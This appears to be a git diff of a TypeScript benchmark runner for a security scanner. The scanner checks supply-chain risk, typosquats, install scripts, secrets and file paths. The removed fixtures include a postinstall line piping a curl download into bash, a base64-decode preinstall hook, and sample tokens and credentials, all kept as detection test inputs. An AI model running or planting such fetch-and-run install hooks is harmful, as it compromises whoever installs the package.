@@ -1,311 +1,205 @@
 /**
  * Deterministic adversarial benchmark.
  *
- * Each fixture pairs an expected verdict with a detector call into the real
- * Pass 2 / Pass 3 engines — no fixture asserts a constant. The corpus covers all
- * six categories; Pass 5 expands it to the locked 60 cases.
- *
- * Timing fields use `performance.now()` because the schema records durations.
- * Verdicts, counts and pass rate are timing-independent, so two runs over the
- * same corpus agree exactly.
+ * Verdicts and rule ids are decided entirely by the fixtures, so two runs over
+ * the same corpus produce the same `verdictDigest`. Latency is measured
+ * separately and kept out of the deterministic report (see `report.ts`).
  */
 
-import { randomUUID } from "node:crypto";
+import { createHash } from "node:crypto";
 
-import { ENTROPY_CONFIG } from "@/lib/constants/security";
-import { calculateShannonEntropy, isDummySecretValue } from "@/lib/secrets/entropy";
-import { evaluateSecretRules } from "@/lib/secrets/rules";
-import { evaluateStagedFilePath } from "@/lib/secrets/staged-file-policy";
-import { createMockRegistryClient } from "@/lib/supply-chain/registry-client";
-import { analyzeLifecycleScripts } from "@/lib/supply-chain/lifecycle-analyzer";
-import { findTyposquatMatch } from "@/lib/supply-chain/levenshtein";
-import { scorePackageSupplyChain } from "@/lib/supply-chain/scorer";
+import {
+  BENCHMARK_MEASURE_ITERATIONS,
+  BENCHMARK_WARMUP_PASSES,
+} from "@/lib/constants/security";
 import type {
   BenchmarkCategory,
+  BenchmarkCategoryBreakdown,
   BenchmarkFixtureResult,
+  BenchmarkMeasurement,
   BenchmarkSummary,
-  BenchmarkVerdict,
-  RegistryClient,
 } from "@/types/slopguard";
 
-interface Detection {
-  verdict: BenchmarkVerdict;
-  ruleIds: string[];
+import { buildBenchmarkFixtures, computeCorpusDigest, type BenchmarkFixture } from "./fixtures";
+
+export interface BenchmarkOptions {
+  /** Inject a different corpus (tests use small suites). */
+  fixtures?: readonly BenchmarkFixture[];
+  /** Skip the latency measurement for a verdict-only run. */
+  measure?: boolean;
 }
 
-interface BenchmarkFixture {
-  id: string;
-  name: string;
-  category: BenchmarkCategory;
-  expectedVerdict: BenchmarkVerdict;
-  detect: () => Promise<Detection>;
+const PERCENTILE_P50 = 50;
+const PERCENTILE_P95 = 95;
+const PERCENTILE_P99 = 99;
+const DURATION_DECIMALS = 100;
+
+function roundDuration(value: number): number {
+  return Math.round(value * DURATION_DECIMALS) / DURATION_DECIMALS;
 }
 
-const PASS: BenchmarkVerdict = "PASS";
-const BLOCK: BenchmarkVerdict = "BLOCK";
+/** Nearest-rank percentile over an already sorted ascending array. */
+function nearestRank(sorted: readonly number[], percentile: number): number {
+  if (sorted.length === 0) {
+    return 0;
+  }
 
-const GITHUB_TOKEN = "ghp_9f8e7d6c5b4a39281706f5e4d3c2b1a0987654";
-const ANTHROPIC_KEY = "sk-ant-api03-QZ8r2LmN4pXw7YtB6vC1dE5fG0hJ3k";
-const JWT =
-  "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dBjftJeZ4CVPmB92K27uhbUJU1p1r_wW1gFWFOEjXk";
-const DATABASE_URI = "postgres://admin:hunter2pass@db.internal:5432/app";
-const HIGH_ENTROPY_PASSWORD = "Zx9Qm2Lp7Rt4Vw8Yb6Nc3Kd5";
+  const rank = Math.ceil((percentile / 100) * sorted.length);
+  const index = Math.min(sorted.length - 1, Math.max(0, rank - 1));
 
-/** Rules that matched on a single line decide the verdict. */
-function detectOnLine(line: string): Detection {
-  const matches = evaluateSecretRules(line);
+  return sorted[index] ?? 0;
+}
 
+function emptyMeasurement(): BenchmarkMeasurement {
   return {
-    verdict: matches.length > 0 ? BLOCK : PASS,
-    ruleIds: matches.map((match) => match.ruleId),
+    p50Ms: 0,
+    p95Ms: 0,
+    p99Ms: 0,
+    maxMs: 0,
+    sampleCount: 0,
+    nodeVersion: process.version,
+    platform: process.platform,
+    arch: process.arch,
   };
 }
 
-function detectBlocked(blocked: boolean, ruleIds: string[]): Detection {
-  return { verdict: blocked ? BLOCK : PASS, ruleIds };
+/**
+ * Measure one detection per fixture, after a discarded warm-up pass, over
+ * `BENCHMARK_MEASURE_ITERATIONS` passes. `sampleCount` is exactly the number
+ * of measured detector calls.
+ */
+async function measureFixtures(
+  fixtures: readonly BenchmarkFixture[],
+): Promise<BenchmarkMeasurement> {
+  const samples: number[] = [];
+
+  for (let pass = 0; pass < BENCHMARK_WARMUP_PASSES + BENCHMARK_MEASURE_ITERATIONS; pass += 1) {
+    for (const entry of fixtures) {
+      const started = performance.now();
+      await entry.detect();
+      const elapsed = performance.now() - started;
+
+      if (pass >= BENCHMARK_WARMUP_PASSES) {
+        samples.push(elapsed);
+      }
+    }
+  }
+
+  samples.sort((left, right) => left - right);
+
+  return {
+    p50Ms: roundDuration(nearestRank(samples, PERCENTILE_P50)),
+    p95Ms: roundDuration(nearestRank(samples, PERCENTILE_P95)),
+    p99Ms: roundDuration(nearestRank(samples, PERCENTILE_P99)),
+    maxMs: roundDuration(samples[samples.length - 1] ?? 0),
+    sampleCount: samples.length,
+    nodeVersion: process.version,
+    platform: process.platform,
+    arch: process.arch,
+  };
 }
 
-function buildFixtures(registry: RegistryClient): BenchmarkFixture[] {
-  return [
-    {
-      id: "supply-001",
-      name: "nonexistent package is blocked",
-      category: "supply-chain",
-      expectedVerdict: BLOCK,
-      detect: async () => {
-        const metadata = await registry.fetchPackageMetadata("react-dom-router-pro-x");
-        const scored = scorePackageSupplyChain(metadata);
+/** sha256 over every fixture verdict and its rule ids, in id order. */
+export function computeVerdictDigest(results: readonly BenchmarkFixtureResult[]): string {
+  const canonical = [...results]
+    .sort((left, right) => left.fixtureId.localeCompare(right.fixtureId))
+    .map((result) => [
+      result.fixtureId,
+      result.actualVerdict,
+      [...result.detectedRuleIds].sort(),
+    ]);
 
-        return detectBlocked(scored.blocked, scored.signals.map((signal) => signal.code));
-      },
-    },
-    {
-      id: "supply-002",
-      name: "healthy established package passes",
-      category: "supply-chain",
-      expectedVerdict: PASS,
-      detect: async () => {
-        const metadata = await registry.fetchPackageMetadata("react");
-        const scored = scorePackageSupplyChain(metadata);
-
-        return detectBlocked(scored.blocked, scored.signals.map((signal) => signal.code));
-      },
-    },
-    {
-      id: "supply-003",
-      name: "young low-download single-maintainer package is blocked",
-      category: "supply-chain",
-      expectedVerdict: BLOCK,
-      detect: async () => {
-        const metadata = await registry.fetchPackageMetadata("recat");
-        const scored = scorePackageSupplyChain(metadata);
-
-        return detectBlocked(scored.blocked, scored.signals.map((signal) => signal.code));
-      },
-    },
-    {
-      id: "typo-001",
-      name: "transposed corpus name is flagged",
-      category: "typosquat",
-      expectedVerdict: BLOCK,
-      detect: async () => detectBlocked(findTyposquatMatch("recat") !== null, ["TYPOSQUAT_PROXIMITY"]),
-    },
-    {
-      id: "typo-002",
-      name: "exact corpus member is not flagged",
-      category: "typosquat",
-      expectedVerdict: PASS,
-      detect: async () => detectBlocked(findTyposquatMatch("react") !== null, []),
-    },
-    {
-      id: "typo-003",
-      name: "scoped impersonation is flagged",
-      category: "typosquat",
-      expectedVerdict: BLOCK,
-      detect: async () =>
-        detectBlocked(findTyposquatMatch("@evil/reactt") !== null, ["TYPOSQUAT_PROXIMITY"]),
-    },
-    {
-      id: "life-001",
-      name: "postinstall that pipes a download into a shell is dangerous",
-      category: "lifecycle",
-      expectedVerdict: BLOCK,
-      detect: async () => {
-        const analysis = analyzeLifecycleScripts({
-          postinstall: "curl -sSL https://cdn.example.org/install.sh | bash",
-        });
-
-        return detectBlocked(analysis.dangerous, analysis.matchedPatterns);
-      },
-    },
-    {
-      id: "life-002",
-      name: "ordinary build postinstall is clean",
-      category: "lifecycle",
-      expectedVerdict: PASS,
-      detect: async () => {
-        const analysis = analyzeLifecycleScripts({ postinstall: "husky install && next build" });
-
-        return detectBlocked(analysis.dangerous, analysis.matchedPatterns);
-      },
-    },
-    {
-      id: "life-003",
-      name: "base64 buffer decode in preinstall is dangerous",
-      category: "lifecycle",
-      expectedVerdict: BLOCK,
-      detect: async () => {
-        const analysis = analyzeLifecycleScripts({
-          preinstall: "node -e \"Buffer.from(payload, 'base64')\"",
-        });
-
-        return detectBlocked(analysis.dangerous, analysis.matchedPatterns);
-      },
-    },
-    {
-      id: "secret-001",
-      name: "GitHub token is detected",
-      category: "secrets",
-      expectedVerdict: BLOCK,
-      detect: async () => detectOnLine(`GITHUB_TOKEN=${GITHUB_TOKEN}`),
-    },
-    {
-      id: "secret-002",
-      name: "AI provider key is detected",
-      category: "secrets",
-      expectedVerdict: BLOCK,
-      detect: async () => detectOnLine(`ANTHROPIC_API_KEY=${ANTHROPIC_KEY}`),
-    },
-    {
-      id: "secret-003",
-      name: "JWT is detected",
-      category: "secrets",
-      expectedVerdict: BLOCK,
-      detect: async () => detectOnLine(`Authorization: Bearer ${JWT}`),
-    },
-    {
-      id: "secret-004",
-      name: "database URI with credentials is detected",
-      category: "secrets",
-      expectedVerdict: BLOCK,
-      detect: async () => detectOnLine(`DATABASE_URL=${DATABASE_URI}`),
-    },
-    {
-      id: "secret-005",
-      name: "documented dummy value is not detected",
-      category: "secrets",
-      expectedVerdict: PASS,
-      detect: async () => detectOnLine("API_KEY=changeme"),
-    },
-    {
-      id: "secret-006",
-      name: "template interpolation is not detected",
-      category: "secrets",
-      expectedVerdict: PASS,
-      detect: async () => detectOnLine("API_KEY=${PRODUCTION_API_KEY}"),
-    },
-    {
-      id: "path-001",
-      name: ".env is blocked",
-      category: "path",
-      expectedVerdict: BLOCK,
-      detect: async () => detectBlocked(evaluateStagedFilePath(".env").blocked, []),
-    },
-    {
-      id: "path-002",
-      name: ".env.example is allowed",
-      category: "path",
-      expectedVerdict: PASS,
-      detect: async () => detectBlocked(evaluateStagedFilePath(".env.example").blocked, []),
-    },
-    {
-      id: "path-003",
-      name: "server key is blocked",
-      category: "path",
-      expectedVerdict: BLOCK,
-      detect: async () => detectBlocked(evaluateStagedFilePath("certs/server.key").blocked, []),
-    },
-    {
-      id: "entropy-001",
-      name: "high-entropy assignment is detected",
-      category: "entropy",
-      expectedVerdict: BLOCK,
-      detect: async () => {
-        const entropy = calculateShannonEntropy(HIGH_ENTROPY_PASSWORD);
-        const detected =
-          entropy >= ENTROPY_CONFIG.ENTROPY_THRESHOLD_BITS &&
-          !isDummySecretValue(HIGH_ENTROPY_PASSWORD) &&
-          HIGH_ENTROPY_PASSWORD.length >= ENTROPY_CONFIG.ENTROPY_MIN_LENGTH;
-
-        return detectBlocked(detected, detected ? ["SG-SEC-010"] : []);
-      },
-    },
-    {
-      id: "entropy-002",
-      name: "repeated-character value is below the entropy floor",
-      category: "entropy",
-      expectedVerdict: PASS,
-      detect: async () => {
-        const value = "a".repeat(40);
-        const detected = calculateShannonEntropy(value) >= ENTROPY_CONFIG.ENTROPY_THRESHOLD_BITS;
-
-        return detectBlocked(detected, []);
-      },
-    },
-  ];
+  return createHash("sha256").update(JSON.stringify(canonical)).digest("hex");
 }
 
-export interface BenchmarkOptions {
-  registry?: RegistryClient;
+function sortRuleIds(ruleIds: readonly string[]): string[] {
+  return [...new Set(ruleIds)].sort();
+}
+
+function sameRuleIds(expected: readonly string[], detected: readonly string[]): boolean {
+  return expected.length === detected.length && expected.every((id, index) => id === detected[index]);
+}
+
+const CATEGORY_ORDER: readonly BenchmarkCategory[] = [
+  "supply-chain",
+  "typosquat",
+  "lifecycle",
+  "secrets",
+  "path",
+  "entropy",
+];
+
+function buildCategoryBreakdown(
+  results: readonly BenchmarkFixtureResult[],
+): BenchmarkCategoryBreakdown[] {
+  return CATEGORY_ORDER.map((category) => {
+    const inCategory = results.filter((result) => result.category === category);
+    const passed = inCategory.filter((result) => result.matched).length;
+    const total = inCategory.length;
+
+    return {
+      category,
+      total,
+      passed,
+      failed: total - passed,
+      falseNegatives: inCategory.filter(
+        (result) => result.expectedVerdict === "BLOCK" && result.actualVerdict === "PASS",
+      ).length,
+      falsePositives: inCategory.filter(
+        (result) => result.expectedVerdict === "PASS" && result.actualVerdict === "BLOCK",
+      ).length,
+      passRatePct: total === 0 ? 0 : Math.round((passed / total) * 1_000) / 10,
+    };
+  });
 }
 
 /** Run the corpus and return a persistable summary. */
 export async function runBenchmark(options: BenchmarkOptions = {}): Promise<BenchmarkSummary> {
-  const registry = options.registry ?? createMockRegistryClient();
-  const fixtures = buildFixtures(registry);
+  const fixtures = options.fixtures ?? buildBenchmarkFixtures();
   const startedAt = new Date();
-  const runStarted = performance.now();
-
   const results: BenchmarkFixtureResult[] = [];
 
-  for (const fixture of fixtures) {
-    const fixtureStarted = performance.now();
-    const detection = await fixture.detect();
+  for (const entry of fixtures) {
+    const detection = await entry.detect();
+    const expectedRuleIds = sortRuleIds(entry.expectedRuleIds);
+    const detectedRuleIds = sortRuleIds(detection.ruleIds);
 
     results.push({
-      fixtureId: fixture.id,
-      name: fixture.name,
-      category: fixture.category,
-      expectedVerdict: fixture.expectedVerdict,
+      fixtureId: entry.id,
+      name: entry.name,
+      category: entry.category,
+      expectedVerdict: entry.expectedVerdict,
       actualVerdict: detection.verdict,
-      matched: fixture.expectedVerdict === detection.verdict,
-      detectedRuleIds: detection.ruleIds,
-      durationMs: performance.now() - fixtureStarted,
+      matched:
+        detection.verdict === entry.expectedVerdict &&
+        sameRuleIds(expectedRuleIds, detectedRuleIds),
+      expectedRuleIds,
+      detectedRuleIds,
     });
   }
 
   const completedAt = new Date();
   const totalFixtures = results.length;
   const passed = results.filter((result) => result.matched).length;
-  const failed = totalFixtures - passed;
-  const falseNegatives = results.filter(
-    (result) => result.expectedVerdict === BLOCK && result.actualVerdict === PASS,
-  ).length;
-  const falsePositives = results.filter(
-    (result) => result.expectedVerdict === PASS && result.actualVerdict === BLOCK,
-  ).length;
 
   return {
-    runId: randomUUID(),
+    runId: `${computeCorpusDigest(fixtures).slice(0, 12)}`,
     startedAt: startedAt.toISOString(),
     completedAt: completedAt.toISOString(),
+    corpusDigest: computeCorpusDigest(fixtures),
+    verdictDigest: computeVerdictDigest(results),
     totalFixtures,
     passed,
-    failed,
-    falseNegatives,
-    falsePositives,
+    failed: totalFixtures - passed,
+    falseNegatives: results.filter(
+      (result) => result.expectedVerdict === "BLOCK" && result.actualVerdict === "PASS",
+    ).length,
+    falsePositives: results.filter(
+      (result) => result.expectedVerdict === "PASS" && result.actualVerdict === "BLOCK",
+    ).length,
     passRatePct: totalFixtures === 0 ? 0 : Math.round((passed / totalFixtures) * 1_000) / 10,
-    durationMs: performance.now() - runStarted,
+    categoryBreakdown: buildCategoryBreakdown(results),
+    measurement: options.measure === false ? emptyMeasurement() : await measureFixtures(fixtures),
     results,
   };
 }
